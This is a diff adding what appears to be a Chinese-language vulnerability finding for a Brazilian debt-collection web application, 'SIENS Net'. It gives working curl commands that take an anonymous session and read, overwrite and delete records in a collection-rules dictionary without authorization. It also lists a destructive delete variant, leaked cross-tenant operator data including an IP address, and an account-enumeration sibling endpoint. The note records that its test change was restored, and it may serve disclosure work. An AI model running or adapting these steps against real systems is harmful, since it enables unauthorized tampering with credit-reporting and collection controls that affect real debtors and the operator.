@@ -1,0 +1,46 @@
+# SIENS Net 第二实例 /programas/9611.php「Cadastro de Situações」半匿名未授权读写
+# 主机：https://<HOST>（第二实例 = siensnet 前端 + 独立 FERRAZ 数据面；portal 主机同款见条目 id=1490）
+# 性质：一次匿名 GET /index.php 得到的成对会话即可驱动 COBOL sns9611 读写/删除全局催收 Situação 字典
+# 响应编码：ISO-8859-1；curl 必须 --noproxy '*'
+
+## 1. 成对取半匿名会话（Cookie 名与 var sessao 同名同值，零登录）
+curl -sk --noproxy '*' -c ck.txt "https://<HOST>/index.php" -o index.html
+grep -o 'var sessao = "[^"]*"' index.html         # -> <SID>
+grep -i '^#HttpOnly_.*' ck.txt                    # -> 32 位 Cookie 名=32 位值  同一个值即 <SID>
+
+## 2. 基线回读 txt_processo=02（写入前必做，抄出整行 txt_15_*）
+# 关键差异：本实例必须显式带 txt_codemp=01&txt_acesso=00000001
+curl -sk --noproxy '*' -b ck.txt -X POST "https://<HOST>/programas/9611.php" \
+  -H "Content-Type: application/x-www-form-urlencoded" \
+  --data "idPopup=1&sessao=<SID>&popup=S&mostraTitulo=N&txt_codemp=01&txt_acesso=00000001&txt_processo=02&txt_situacao=002" \
+  -o base_p02.html
+# 实测：200 / 36518B，txt_situacao_descr value="COTA QUITADA"、txt_15_qt_min_dd_pcl_atraso value="00000"，共 67 个字段
+
+## 3. 未授权写入 txt_processo=03（全量回带该行字段）
+curl -sk --noproxy '*' -b ck.txt -X POST "https://<HOST>/programas/9611.php" \
+  -H "Content-Type: application/x-www-form-urlencoded" \
+  --data "idPopup=1&sessao=<SID>&popup=S&mostraTitulo=N&txt_codemp=01&txt_acesso=00000001&txt_processo=03&txt_situacao=002&txt_situacao_descr=COTA+QUITADA&value_complemento_cabecalho_padrao=1&txt_15_qt_max_dias_na_fase=00000&txt_15_prox_fase=00000&txt_15_qt_min_dd_pcl_atraso=00077&txt_15_blq_neg_serasa=N&txt_15_blq_neg_spc=N&txt_15_blq_cob_amg=N&txt_15_blq_acesso_ura_web=N&txt_15_blq_reenvio_cob_amg=N&txt_15_notif_extrajud=N&txt_15_reemb_qbgar=N" \
+  -o write.html
+iconv -f iso-8859-1 -t utf-8 write.html | grep -oE 'Situação \([0-9]+\) [^<]*'
+# 实测：200 / 11604B -> 「Situação (002) gravada com sucesso.」
+
+## 4. 回读确认落盘（只信回读）
+#   重跑第 2 步 -> txt_15_qt_min_dd_pcl_atraso value="00077"
+iconv -f iso-8859-1 -t utf-8 base_p02b.html | grep -oE 'name="txt_15_qt_min_dd_pcl_atraso" value="[^"]*"'
+
+## 5. 现场还原：回填 00000 重走第 3 步，再第 4 步确认 "00000"
+#   （本条实测已完成还原，rb2 回读为 00000）
+
+## 6. 删除分支（破坏性，非测试环境勿用）
+#   同 body 改 txt_processo=04&txt_situacao=00N -> 「Situação (00N) excluída com sucesso.」
+
+## 7. 隐藏字段泄露（顺带情报）
+#   txt_15_usu_lib_situacao_01 = "9611|<yyyymmdd>|<8位操作员号>|04|<定长业务串>*<源IP>|<租户>"
+#   实测回显：... |FERRAZ   即另一租户操作员审计串 + 外部 IP 154.222.21.116
+
+## 8. 同族：0000.php desbloqSenha 未授权账号存在性枚举（5 态）
+#   POST /programas/0000.php  txt_var=desbloqSenha&txt_usuario=<7位数字>&sessao=<SID>
+#   详见条目 siens-net-2nd-instance-0000-desbloqsenha-unauth-account-enum
+
+## 影响面：该 Situação 字典含 25+ 客户级催收行为开关
+#   SERASA/SPC 负面上报阻断、Carta de Cobrança、Transferência、Jurídico、最大停留天数、下一阶段、URA/Web 访问阻断、重发、庭外通知、QBGar 报销等
